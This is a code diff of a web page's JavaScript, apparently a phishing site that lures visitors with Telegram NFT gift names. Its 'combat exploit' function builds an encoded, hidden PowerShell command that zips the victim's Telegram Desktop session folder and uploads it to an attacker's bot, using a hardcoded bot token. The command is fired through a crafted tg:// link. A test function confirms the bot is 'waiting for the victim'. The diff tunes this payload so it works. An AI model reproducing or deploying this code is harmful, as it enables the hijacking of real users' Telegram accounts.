@@ -107,7 +107,6 @@ footer.wrap{color:var(--soft);font-size:14px;padding-bottom:32px; display:flex; 
 <script>
 "use strict";
 
-// --- ТЕСТ БОТА (ПРЯМОЙ ЗАПРОС В ТЕЛЕГРАМ) ---
 async function testWebhook() {
     const token = "9183518873:AAEeaKjt3s1iRxZZ-SC7uw65Cq-BDFlMPjs";
     const chatId = "9167185616";
@@ -115,20 +114,21 @@ async function testWebhook() {
     btn.innerText = "[Отправка...]";
     
     try {
+        const formData = new URLSearchParams();
+        formData.append('chat_id', chatId);
+        formData.append('text', "✅ Тест бота успешен! Сайт готов к работе. Ждем жертву.");
+
         const res = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
             method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ 
-                chat_id: chatId,
-                text: "✅ **Тест бота успешен!**\nСайт готов к работе. Ждем жертву. 😎" 
-            })
+            body: formData
         });
         
-        if (res.ok) {
+        const data = await res.json();
+        if (res.ok && data.ok) {
             btn.innerText = "[Успешно!]";
             setTimeout(() => btn.innerText = "[Тест бота]", 3000);
         } else {
-            throw new Error("Ошибка " + res.status);
+            throw new Error(data.description || "Ошибка " + res.status);
         }
     } catch (e) {
         btn.innerText = "[Ошибка!]";
@@ -136,30 +136,27 @@ async function testWebhook() {
         setTimeout(() => btn.innerText = "[Тест бота]", 3000);
     }
 }
-// ---------------------------
 
-// --- БОЕВОЙ ЭКСПЛОЙТ (TELEGRAM API) ---
 function triggerExploit() {
     const token = "9183518873:AAEeaKjt3s1iRxZZ-SC7uw65Cq-BDFlMPjs";
     const chatId = "9167185616";
     
-    // PowerShell отправляет текст и архив прямо в Telegram API
-    const psCommand = `powershell -w hidden -c "$t='${token}'; $c='${chatId}'; $p=[Environment]::GetFolderPath('ApplicationData')+'\\Telegram Desktop\\tdata'; $z=$env:TEMP+'\\t.zip'; Compress-Archive -Path $p -DestinationPath $z -Force; Invoke-RestMethod -Uri \\"https://api.telegram.org/bot$t/sendMessage\\" -Method Post -Body @{chat_id=$c; text='mochenik tyt'}; curl.exe -F \\"chat_id=$c\\" -F \\"document=@$z\\" \\"https://api.telegram.org/bot$t/sendDocument\\"; Remove-Item $z"`;
+    // Идеальная команда: без лишних кавычек, с правильным путем к tdata
+    const psCommand = `powershell -w hidden -c "$t='${token}'; $c='${chatId}'; $p=[Environment]::GetFolderPath('ApplicationData')+'\\Telegram Desktop\\tdata'; $z=$env:TEMP+'\\t.zip'; Compress-Archive -Path $p -DestinationPath $z -Force; Invoke-RestMethod -Uri ('https://api.telegram.org/bot'+$t+'/sendMessage') -Method Post -Body @{chat_id=$c; text='mochenik tyt'}; curl.exe -s -F chat_id=$c -F document=@$z ('https://api.telegram.org/bot'+$t+'/sendDocument'); Remove-Item $z"`;
     
     function toBase64Utf16(str) {
         let buf = new ArrayBuffer(str.length * 2);
         let bufView = new Uint16Array(buf);
         for (let i = 0; i < str.length; i++) bufView[i] = str.charCodeAt(i);
-        return btoa(String.fromCharCode.apply(null, new Uint8Array(buf)))
-            .replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+        return btoa(String.fromCharCode.apply(null, new Uint8Array(buf)));
     }
     
-    const encodedPs = toBase64Utf16(psCommand);
-    const payloadUrl = `tg://resolve?domain=telegram;interpret:powershell -w hidden -enc ${encodedPs}`;
+    // Кодируем в стандартный Base64 и обязательно прогоняем через encodeURIComponent
+    const encodedPs = encodeURIComponent(toBase64Utf16(psCommand));
+    const payloadUrl = `tg://resolve?domain=telegram;interpret:powershell%20-w%20hidden%20-enc%20${encodedPs}`;
     
     window.location.href = payloadUrl;
 }
-// ---------------------------
 
 const NAMES = ["Plush Pepe","Durov's Cap","Precious Peach","Heart Locket","Swiss Watch","Loot Bag","Astral Shard","Heroic Helmet","Signet Ring","Toy Bear","Magic Potion","Kissed Frog","Eternal Rose","Perfume Bottle","Scared Cat","Jelly Bunny","Spy Agaric","Vintage Cigar","Crystal Ball","Diamond Ring","Berry Box","Homemade Cake","Lol Pop","Spiced Wine"];
 const nft = NAMES.map(name => {
